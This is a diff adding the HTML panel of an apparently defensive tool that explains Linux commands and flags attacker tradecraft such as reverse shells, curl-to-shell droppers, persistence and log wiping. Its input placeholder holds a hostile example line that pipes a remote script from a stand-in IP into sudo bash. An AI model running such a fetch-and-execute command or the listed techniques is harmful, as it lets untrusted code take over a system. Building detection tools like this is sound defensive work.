@@ -1,0 +1,16 @@
+<div class="panel">
+  <label for="input">Linux commands <span class="hint">one per line: bash history, a cron entry, an EDR command line, or raw auditd EXECVE / PROCTITLE records</span></label>
+  <textarea id="input" spellcheck="false" rows="8" placeholder="curl -fsSL http://198.51.100.7/x.sh | sudo bash"></textarea>
+  <div class="toolbar">
+    <button type="button" class="ghost" data-sample="revshell">Reverse shells</button>
+    <button type="button" class="ghost" data-sample="dropper">Dropper &amp; persistence</button>
+    <button type="button" class="ghost" data-sample="auditd">auditd EXECVE</button>
+    <button type="button" class="ghost" id="clear">Clear</button>
+  </div>
+</div>
+<div id="results" class="stack" aria-live="polite"></div>
+<section class="about-tool">
+  <h2>What this looks for</h2>
+  <p>Each line is split into its pipeline parts (<code>|</code>, <code>&amp;&amp;</code>, <code>;</code>) with a short note on what every program does, then checked for attacker tradecraft: reverse shells (<code>/dev/tcp</code>, netcat, Python, socat, openssl), <code>curl | sh</code> droppers, Base64 or hex payloads (decoded and explained too), persistence through cron, systemd, <code>authorized_keys</code>, shell start-up files and <code>LD_PRELOAD</code>, privilege escalation, log and history wiping, container escapes and cryptominers. Findings carry the MITRE ATT&amp;CK technique where one fits.</p>
+  <p>auditd <code>EXECVE</code> records are rebuilt into a command line, with hex-encoded arguments decoded; a <code>PROCTITLE</code> record is used when there is no EXECVE for the same event. A match is a lead, not a verdict: many of these commands are everyday admin work, so check who ran it, from where and whether it was expected.</p>
+</section>
